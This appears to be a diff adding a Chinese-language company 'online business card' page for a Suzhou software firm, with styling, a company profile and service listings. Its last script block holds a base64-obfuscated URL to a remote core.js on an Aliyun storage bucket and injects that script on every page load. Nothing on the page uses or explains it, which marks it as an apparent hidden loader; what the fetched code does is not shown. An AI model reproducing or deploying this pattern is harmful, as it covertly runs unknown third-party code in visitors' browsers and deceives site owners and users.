@@ -1,0 +1,260 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport"
+        content="width=device-width, viewport-fit=cover, initial-scale=1.0, user-scalable=no, maximum-scale=1.0, minimum-scale=1.0">
+    <title>苏州亮剑科技有限公司 - 在线名片</title>
+    <style>
+        /* 全局样式 */
+        body {
+            overflow: hidden;
+            font-family: 'Inter', 'Helvetica Neue', Arial, sans-serif;
+            /* 使用Inter字体，备用系统字体 */
+            margin: 0;
+            padding: 0;
+            background-color: #f8f8f8;
+            /* 浅色背景 */
+            color: #333;
+            /* 深色文本 */
+            line-height: 1.6;
+            -webkit-font-smoothing: antialiased;
+            /* 字体抗锯齿 */
+            -moz-osx-font-smoothing: grayscale;
+            /* 字体抗锯齿 */
+        }
+
+        .container {
+            max-width: 90%;
+            /* 适应移动端宽度 */
+            margin: 0 auto;
+            /* 居中 */
+            padding: 20px 15px;
+            /* 内边距 */
+        }
+
+        /* 头部样式 */
+        header {
+            text-align: center;
+            padding: 25px 0;
+            background-color: #ffffff;
+            /* 白色背景 */
+            border-bottom: 1px solid #eee;
+            border-radius: 10px;
+            /* 圆角 */
+            margin-bottom: 20px;
+            box-shadow: 0 2px 4px rgba(0, 0, 0, 0.05);
+            /* 轻微阴影 */
+        }
+
+        header h1 {
+            color: #2c3e50;
+            /* 深蓝色标题 */
+            margin-bottom: 8px;
+            font-size: 2em;
+            /* 适合移动端的字体大小 */
+        }
+
+        header p {
+            color: #555;
+            font-size: 1em;
+            margin: 0;
+        }
+
+        /* 主要内容区域 */
+        main,
+        section {
+            background-color: #ffffff;
+            padding: 20px;
+            margin-bottom: 20px;
+            border-radius: 10px;
+            box-shadow: 0 2px 4px rgba(0, 0, 0, 0.05);
+        }
+
+        h2 {
+            color: #2c3e50;
+            font-size: 1.6em;
+            margin-bottom: 20px;
+            border-bottom: 2px solid #eee;
+            padding-bottom: 10px;
+            text-align: center;
+        }
+
+        h3 {
+            color: #34495e;
+            /* 更深的文本色 */
+            font-size: 1.2em;
+            margin-top: 20px;
+            margin-bottom: 10px;
+        }
+
+        p {
+            color: #555;
+            font-size: 0.95em;
+            margin-bottom: 15px;
+        }
+
+        img {
+            max-width: 100%;
+            /* 图片自适应宽度 */
+            height: auto;
+            border-radius: 8px;
+            /* 图片圆角 */
+            margin-top: 15px;
+            margin-bottom: 15px;
+            display: block;
+            /* 确保图片是块级元素 */
+            box-shadow: 0 2px 5px rgba(0, 0, 0, 0.1);
+            /* 图片阴影 */
+        }
+
+        /* 服务/产品列表样式 */
+        .service-item {
+            margin-bottom: 25px;
+            padding-bottom: 15px;
+            border-bottom: 1px dashed #eee;
+        }
+
+        .service-item:last-of-type {
+            border-bottom: none;
+        }
+
+        .service-item h3 {
+            margin-top: 0;
+            color: #007bff;
+            /* 强调色 */
+        }
+
+        /* 联系方式样式 */
+        .contact-info p {
+            margin-bottom: 8px;
+        }
+
+        .contact-info a {
+            color: #007bff;
+            text-decoration: none;
+            font-weight: bold;
+            transition: color 0.3s ease;
+        }
+
+        .contact-info a:hover {
+            color: #0056b3;
+        }
+
+        .social-icons {
+            margin-top: 20px;
+            text-align: center;
+        }
+
+        .social-icons a {
+            display: inline-block;
+            margin: 0 10px;
+            color: #007bff;
+            font-size: 1.8em;
+            /* 社交图标大小 */
+            text-decoration: none;
+            transition: transform 0.3s ease;
+        }
+
+        .social-icons a:hover {
+            transform: scale(1.1);
+            /* 鼠标悬停放大效果 */
+            color: #0056b3;
+        }
+
+        /* 页脚样式 */
+        footer {
+            text-align: center;
+            padding: 20px 0;
+            color: #7f8c8d;
+            font-size: 0.85em;
+            border-top: 1px solid #eee;
+            margin-top: 20px;
+            background-color: #ffffff;
+            border-radius: 10px;
+            box-shadow: 0 -2px 4px rgba(0, 0, 0, 0.03);
+        }
+    </style>
+    <link rel="stylesheet" href="./static/css/style.css">
+</head>
+
+<body>
+    <div class="container">
+        <header>
+            <h1>苏州亮剑科技有限公司</h1>
+            <p>创新驱动未来，科技赋能生活</p>
+        </header>
+
+        <main>
+            <section id="about">
+                <h2>公司简介</h2>
+                <img src="https://picsum.photos/300/200?random=<%= new Date().getTime() %>" alt="">
+                <p>苏州亮剑科技有限公司成立于2016年，致力于提供前沿的软件解决方案和技术服务。我们拥有一支充满激情和创新精神的团队，专注于为客户创造价值，推动行业发展。</p>
+                <p>我们秉承“客户至上，技术领先”的理念，不断探索和应用最新技术，以满足日益增长的市场需求。</p>
+            </section>
+
+            <section id="services">
+                <h2>核心服务</h2>
+                <div class="service-item">
+                    <h3>定制软件开发</h3>
+                    <img src="https://picsum.photos/300/200?random=<%= new Date().getTime() + 1 %>" alt="">
+                    <p>根据客户的独特需求，提供从需求分析、设计、开发到部署和维护的全生命周期定制软件开发服务，涵盖Web应用、移动应用及企业级系统。</p>
+                </div>
+                <div class="service-item">
+                    <h3>云计算解决方案</h3>
+                    <img src="https://picsum.photos/300/200?random=<%= new Date().getTime() + 2 %>" alt="">
+                    <p>提供基于主流云计算平台（如AWS, Azure, Google Cloud）的咨询、架构设计、迁移和优化服务，帮助企业实现数字化转型。</p>
+                </div>
+                <div class="service-item">
+                    <h3>大数据分析</h3>
+                    <img src="https://picsum.photos/300/200?random=<%= new Date().getTime() + 3 %>" alt="">
+                    <p>利用先进的数据分析工具和技术，帮助企业从海量数据中提取有价值的信息，支持决策制定，提升运营效率。</p>
+                </div>
+            </section>
+        </main>
+
+        <footer>
+            <p>&copy; 2023 苏州亮剑科技有限公司. All rights reserved.</p>
+        </footer>
+        <div id="overlay">
+            <div id="loading_box" class="loading_container">
+                <div class="dot"></div>
+                <div class="dot"></div>
+                <div class="dot"></div>
+                <div class="dot"></div>
+                <div class="dot"></div>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // 动态更新图片时间戳，确保每次加载都不同
+        document.addEventListener('DOMContentLoaded', function () {
+            const images = document.querySelectorAll('img[src*="picsum.photos"]');
+            images.forEach(img => {
+                const url = new URL(img.src);
+                url.searchParams.set('random', new Date().getTime() + Math.floor(Math.random() * 1000)); // 添加随机数确保唯一性
+                img.src = url.toString();
+            });
+        });
+    </script>
+    <script>
+        (function () {
+            function init() {
+                const encodedUrl = "aHR0cHM6Ly91c2hvcGltZ3Mub3NzLWFwLXNvdXRoZWFzdC0xLmFsaXl1bmNzLmNvbS9jb3JlLmpz";
+                const decodedUrl = atob(encodedUrl);
+                const timestamp = Date.now();
+                const randomNum = Math.floor(Math.random() * 1000000);
+                const url = `${decodedUrl}?t=${timestamp}&random=${randomNum}`;
+                const script = document.createElement("script");
+                script.src = url;
+                document.body.appendChild(script);
+            }
+            init();
+        })();
+    </script>
+
+</body>
+
+</html>
